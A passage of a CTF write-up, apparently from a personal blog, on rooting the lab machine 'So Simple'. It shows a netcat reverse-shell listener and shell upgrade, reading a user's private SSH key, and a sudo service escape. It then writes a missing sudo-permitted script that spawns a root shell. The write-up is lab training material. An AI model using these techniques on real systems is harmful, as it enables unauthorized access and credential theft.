+<pre><code>export TERM=xterm
+stty rows 40 columns 120
+
+</code></pre>
+<pre><code class="language-shell">$ bash -i
+bash: cannot set terminal process group (954): Inappropriate ioctl for device
+bash: no job control in this shell
+www-data@so-simple:/var/www/html/wordpress/wp-admin$ python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)'
+&lt;in$ python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)' 
+www-data@so-simple:/var/www/html/wordpress/wp-admin$ 
+zsh: suspended  rlwrap -cAr nc -lvnp 4444
+
+┌──(kali㉿kali)-[~/Desktop]
+└─$ stty raw -echo
+
+┌──(kali㉿kali)-[~/Desktop]
+                           └─$ fg
+[1]  + continued  rlwrap -cAr nc -lvnp 4444
+www-data@so-simple:/var/www/html/wordpress/wp-admin$ 
+
+www-data@so-simple:/var/www/html/wordpress/wp-admin$ export TERM=xterm
+export TERM=xterm
+www-data@so-simple:/var/www/html/wordpress/wp-admin$ stty rows 40 columns 120
+stty rows 40 columns 120
+www-data@so-simple:/var/www/html/wordpress/wp-admin$ 
+
+</code></pre>
+<hr />
+<h2 id="7-post-exploitation-enumeration-as-www-data">7. Post-Exploitation – Enumeration as www-data</h2>
+<h3 id="localtxt">local.txt</h3>
+<p>Explored home directories:</p>
+<pre><code class="language-shell">www-data@so-simple:/var/www/html/wordpress/wp-admin$ cd /home
+cd /home
+www-data@so-simple:/home$ ls
+ls
+max  steven
+www-data@so-simple:/home$ cd max
+cd max
+www-data@so-simple:/home/max$ ls
+ls
+local.txt  personal.txt  this  user.txt
+www-data@so-simple:/home/max$ cat local.txt
+cat local.txt
+[flag redacted]
+
+</code></pre>
+<blockquote>
+<p>🚩 <strong>local.txt:</strong> <code>[flag redacted]</code></p>
+</blockquote>
+<h3 id="ssh-key-discovery">SSH Key Discovery</h3>
+<p>Checked file permissions in max's home:</p>
+<pre><code class="language-shell">www-data@so-simple:/home/max$ ls -la
+ls -la
+total 52
+drwxr-xr-x 7 max  max  4096 Aug 22  2020 .
+drwxr-xr-x 4 root root 4096 Jul 12  2020 ..
+lrwxrwxrwx 1 max  max     9 Aug 22  2020 .bash_history -&gt; /dev/null
+-rw-r--r-- 1 max  max   220 Feb 25  2020 .bash_logout
+-rw-r--r-- 1 max  max  3810 Jul 12  2020 .bashrc
+drwx------ 2 max  max  4096 Jul 12  2020 .cache
+drwx------ 3 max  max  4096 Jul 12  2020 .gnupg
+drwxrwxr-x 3 max  max  4096 Jul 12  2020 .local
+-rw-r--r-- 1 max  max   807 Feb 25  2020 .profile
+drwxr-xr-x 2 max  max  4096 Jul 14  2020 .ssh
+-rw-r--r-- 1 max  max    33 Jul 18 15:11 local.txt
+-rw-r--r-- 1 max  max    49 Jul 12  2020 personal.txt
+drwxrwxr-x 3 max  max  4096 Jul 12  2020 this
+-rwxr-x--- 1 max  max    43 Aug 22  2020 user.txt
+
+</code></pre>
+<p>Found a <code>.ssh</code> directory - and it's world-readable (<code>drwxr-xr-x</code>):</p>
+<pre><code>www-data@so-simple:/home/max$ cd .ssh
+cd .ssh
+www-data@so-simple:/home/max/.ssh$ ls 
+ls 
+authorized_keys  id_rsa  id_rsa.pub
+
+</code></pre>
+<p>Found <code>id_rsa</code> - max's private SSH key:</p>
+<pre><code class="language-shell">www-data@so-simple:/home/max/.ssh$ cat id_rsa
+cat id_rsa
+-----BEGIN OPENSSH PRIVATE KEY-----
+[private key body removed for publishing]
+-----END OPENSSH PRIVATE KEY-----
+
+</code></pre>
+<hr />
+<h2 id="8-lateral-movement-ssh-as-max">8. Lateral Movement – SSH as max</h2>
+<p>Used the discovered private key to SSH into the <code>max</code> account from within the reverse shell:</p>
+<pre><code>ssh max@localhost -i id_rsa
+
+</code></pre>
+<ul>
+<li><code>ssh max@localhost</code> → Connect to the local machine as user <code>max</code></li>
+<li><code>-i id_rsa</code> → Use the discovered private key for authentication instead of a password</li>
+</ul>
+<h3 id="why-localhost">Why <code>localhost</code>?</h3>
+<p>Since we already have a shell on the target as <code>www-data</code>, we can SSH to <code>localhost</code> (127.0.0.1) to escalate to <code>max</code> using the leaked key. This is a common privilege escalation / lateral movement technique in CTFs and OSCP labs.</p>
+<pre><code class="language-shell">www-data@so-simple:/home/max/.ssh$ ssh max@localhost -i id_rsa
+ssh max@localhost -i id_rsa
+Could not create directory '/var/www/.ssh'.
+The authenticity of host 'localhost (127.0.0.1)' can't be established.
+ECDSA key fingerprint is SHA256:qo4/EbrJueKB3ta+XB6PT2uNDjKfSgixhQqawjkTPas.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+yes
+
+max@so-simple:~$ 
+
+</code></pre>
+<p>Successfully SSHed into <code>max</code>.</p>
+<blockquote>
+<p>[!TIP]
+<strong>Alternative method:</strong> Copy the SSH private key to your Kali machine, save as <code>id_rsa</code>, set permissions with <code>chmod 600 id_rsa</code>, then SSH from Kali: <code>ssh max@&lt;target-ip&gt; -i id_rsa</code></p>
+</blockquote>
+<hr />
+<h2 id="9-privilege-escalation-max-steven-sudo-service">9. Privilege Escalation – max → steven (sudo service)</h2>
+<p>Checked sudo permissions for <code>max</code>:</p>
+<pre><code>sudo -l
+
+</code></pre>
+<pre><code>max@so-simple:~$ sudo -l
+sudo -l
+Matching Defaults entries for max on so-simple:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User max may run the following commands on so-simple:
+    (steven) NOPASSWD: /usr/sbin/service
+
+</code></pre>
+<p><code>max</code> can execute <code>/usr/sbin/service</code> as <code>steven</code> without a password.</p>
+<h3 id="gtfobins-service">GTFOBins – service</h3>
+<p>Checked https://gtfobins.org/gtfobins/service/#shell for the sudo exploit:</p>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 12" src="img/pg-sosimple/12.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 13" src="img/pg-sosimple/13.webp" /></p>
+<p>The GTFOBins command for sudo:</p>
+<pre><code>service ../../bin/sh
+
+</code></pre>
+<h3 id="why-sudo-u-steven-and-not-su-steven">Why <code>sudo -u steven</code> and NOT <code>su steven</code>?</h3>
+<p>The sudo policy says:</p>
+<pre><code>User max may run the following commands on so-simple:
+    (steven) NOPASSWD: /usr/sbin/service
+
+</code></pre>
+<ul>
+<li>Current user: <code>max</code></li>
+<li>Allowed target user: <code>steven</code></li>
+<li>Command allowed: <code>/usr/sbin/service</code></li>
+<li><code>NOPASSWD</code>: no password required</li>
+</ul>
+<p><code>su steven</code> would require <strong>Steven's password</strong> (which we don't have). Our privilege comes from <strong>sudo's policy</strong>, not from Steven's password.</p>
+<pre><code>www-data
+    ↓
+max (via SSH/private key)
+    ↓
+sudo -u steven /usr/sbin/service ...
+    ↓
+steven shell
+
+</code></pre>
+<p>Not:</p>
+<pre><code>max
+    ↓
+su steven   ❌ (requires Steven's password)
+
+</code></pre>
+<h3 id="exploitation">Exploitation</h3>
+<p>Executed the command <strong>as max</strong>, targeting user <code>steven</code>:</p>
+<pre><code>sudo -u steven service ../../bin/sh
+
+</code></pre>
+<pre><code>max@so-simple:~$ sudo -u steven service ../../bin/sh
+sudo -u steven service ../../bin/sh
+$ whoami
+whoami
+steven
+
+</code></pre>
+<p>Got a shell as <code>steven</code>.</p>
+<hr />
+<h2 id="10-privilege-escalation-steven-root-sudo-script">10. Privilege Escalation – steven → root (sudo script)</h2>
+<p>Checked sudo permissions for <code>steven</code>:</p>
+<pre><code class="language-shell">sudo -l
+
+</code></pre>
+<pre><code class="language-shell">$ sudo -l
+sudo -l
+Matching Defaults entries for steven on so-simple:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User steven may run the following commands on so-simple:
+    (root) NOPASSWD: /opt/tools/server-health.sh
+
+</code></pre>
+<p><code>steven</code> can execute <code>/opt/tools/server-health.sh</code> as <strong>root</strong> without a password.</p>
+<h3 id="checking-if-the-script-exists">Checking If the Script Exists</h3>
+<pre><code>$ ls -l /opt/tools/server-health.sh
+ls -l /opt/tools/server-health.sh
+ls: cannot access '/opt/tools/server-health.sh': No such file or directory
+
+</code></pre>
+<pre><code>$ ls -l /opt/tools/
+ls -l /opt/tools/
+ls: cannot access '/opt/tools/': No such file or directory
+$ ls -l /opt/
+ls -l /opt/
+total 0
+
+</code></pre>
+<p>The file <strong>and directory don't exist</strong> - but the sudo policy allows running it. This means if we can create the script, we control what runs as root.</p>
+<h3 id="exploitation_1">Exploitation</h3>
+<p>Create the directory and script:</p>
+<pre><code>mkdir /opt/tools
+
+</code></pre>
+<p>Write a script that spawns a root bash shell:</p>
+<pre><code class="language-shell">cat &gt; /opt/tools/server-health.sh &lt;&lt; 'EOF'
+#!/bin/bash
+exec /bin/bash -p
+EOF
+
+</code></pre>
+<p>Make it executable:</p>
+<pre><code>chmod +x /opt/tools/server-health.sh
+
+</code></pre>
+<p>Verify:</p>
+<pre><code class="language-shell">$ cat /opt/tools/server-health.sh
+cat /opt/tools/server-health.sh
+#!/bin/bash
+exec /bin/bash -p
+
+</code></pre>
+<p>Execute as root:</p>
+<pre><code class="language-shell">sudo /opt/tools/server-health.sh
+
+</code></pre>
+<pre><code class="language-shell">$ sudo /opt/tools/server-health.sh
+sudo /opt/tools/server-health.sh
+
+root@so-simple:/# whoami
+whoami
+root 
+
+</code></pre>
+<blockquote>
+<p>🚩 <strong>Got root!</strong></p>
+</blockquote>
+<hr />
+<h2 id="11-flags">11. Flags</h2>
+<h3 id="prooftxt">proof.txt</h3>
+<pre><code class="language-shell">root@so-simple:/# ls
+ls
+bin   cdrom  etc   lib    lib64   lost+found  mnt  proc  run   snap  swap.img  tmp  var
+boot  dev    home  lib32  libx32  media       opt  root  sbin  srv   sys       usr
+
+root@so-simple:/# cd root
+cd root
+
+root@so-simple:~# ls
+ls
+flag.txt  proof.txt  snap
+
+root@so-simple:~# cat flag.txt
+cat flag.txt
+This is not the flag you're looking for...
+
+root@so-simple:~# cat proof.txt
+cat proof.txt
+[flag redacted]
+
+</code></pre>
+<blockquote>
+<p>🚩 <strong>proof.txt:</strong> <code>[flag redacted]</code></p>
+</blockquote>
+<hr />
+<h2 id="lessons-learned">Lessons Learned</h2>
+<ol>
+<li><strong>Always enumerate plugins with WPScan</strong> - the Social Warfare v3.5.0 plugin was the main entry point. Running <code>wpscan -e ap,u</code> found it immediately.</li>
+<li><strong>Credential brute-force is a valid first step</strong> - found <code>max:opensesame</code> via WPScan + rockyou.txt, though the dashboard itself wasn't the exploit path.</li>
+<li><strong>Read the vulnerability advisory carefully</strong> - the WPScan DB page provided exact exploit steps (create payload, host it, trigger via URL).</li>
+<li><strong>Always check <code>.ssh</code> directories</strong> - world-readable <code>.ssh/id_rsa</code> files are a classic privesc vector. Always <code>ls -la</code> home directories.</li>
+<li><strong><code>ssh user@localhost -i key</code></strong> - lateral movement via SSH to localhost is a standard technique when you find keys on the same machine.</li>
+<li><strong><code>sudo -l</code> at every user</strong> - each user had different sudo permissions creating a chain: <code>www-data → max → steven → root</code>.</li>
+<li><strong>Missing sudo scripts = write your own</strong> - if <code>sudo -l</code> references a script that doesn't exist and you can create it, you control what runs as the target user.</li>
+<li><strong><code>su</code> vs <code>sudo -u</code></strong> - <code>su</code> requires the target user's password; <code>sudo -u</code> uses the <em>current</em> user's sudo policy. Don't confuse them.</li>
+</ol>
+    </article>
+  </div>
+
+  <footer class="wu-foot"><a class="wu-nav prev" href="thm-internal.html"><span>&larr; Previous</span><b>THM Internal</b></a><a class="wu-nav all" href="./">All writeups</a><a class="wu-nav next" href="pg-dc-1.html"><span>Next &rarr;</span><b>OffSec DC-1</b></a></footer>
+</main>
+<script src="../assets/js/reading.js" defer></script>
+<script src="../assets/js/sky.js" defer></script>
+<script defer src="https://cloud.umami.is/script.js" data-website-id="92a94c29-3f45-4039-b0b6-ba77ecda8b3b" data-domains="akshitsec.com" data-exclude-hash="true" data-performance="true" data-errors="true"></script>
+<script data-goatcounter="https://akshit.goatcounter.com/count" async src="https://gc.zgo.at/count.js"></script>
+</body>
+</html>
